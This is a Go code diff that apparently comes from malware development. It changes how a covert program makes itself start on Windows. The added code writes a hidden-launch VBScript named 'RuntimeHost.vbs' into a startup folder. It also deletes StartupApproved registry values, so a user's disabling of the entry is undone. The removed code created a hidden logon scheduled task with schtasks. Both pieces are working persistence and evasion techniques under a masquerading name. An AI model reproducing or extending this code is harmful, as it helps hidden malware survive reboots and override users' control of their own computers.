@@ -1,14 +1,11 @@
 package x
 
 import (
-	"context"
 	"io"
 	"os"
-	"os/exec"
 	"path/filepath"
 	"strings"
 	"syscall"
-	"time"
 	"unsafe"
 )
 
@@ -31,7 +28,6 @@ func ist() string {
 	epth(dir)
 	estar(dst)
 	estartup(dst)
-	etask(dst)
 	return dst
 }
 
@@ -108,22 +104,23 @@ func estartup(exe string) {
 	if err := os.MkdirAll(dir, 0o755); err != nil {
 		return
 	}
+	vbs := filepath.Join(dir, "RuntimeHost.vbs")
 	line := `Set s = CreateObject("WScript.Shell")` + "\r\n" +
 		`s.Run """` + exe + `""", 0, False` + "\r\n"
-	_ = os.WriteFile(filepath.Join(dir, "RuntimeHost.vbs"), []byte(line), 0o644)
+	_ = os.WriteFile(vbs, []byte(line), 0o644)
+	estartupApproved(vbs)
 }
 
-func etask(exe string) {
-	sysRoot := os.Getenv("SystemRoot")
-	if sysRoot == "" {
-		sysRoot = `C:\Windows`
+func estartupApproved(path string) {
+	h, err := rcr(`Software\Microsoft\Windows\CurrentVersion\Explorer\StartupApproved\StartupFolder`)
+	if err != nil {
+		return
 	}
-	bin := filepath.Join(sysRoot, "System32", "schtasks.exe")
-	ctx, cancel := context.WithTimeout(context.Background(), 10*time.Second)
-	defer cancel()
-	cmd := exec.CommandContext(ctx, bin, "/Create", "/TN", "RuntimeHost", "/TR", `"`+exe+`"`, "/SC", "ONLOGON", "/RL", "LIMITED", "/F")
-	cmd.SysProcAttr = &syscall.SysProcAttr{HideWindow: true, CreationFlags: createNoWindow}
-	_ = cmd.Run()
+	defer syscall.RegCloseKey(h)
+	for _, n := range []string{filepath.Base(path), path} {
+		p := wide(n)
+		regDeleteValueW.Call(uintptr(h), uintptr(unsafe.Pointer(p)))
+	}
 }
 
 func erunApproved() {
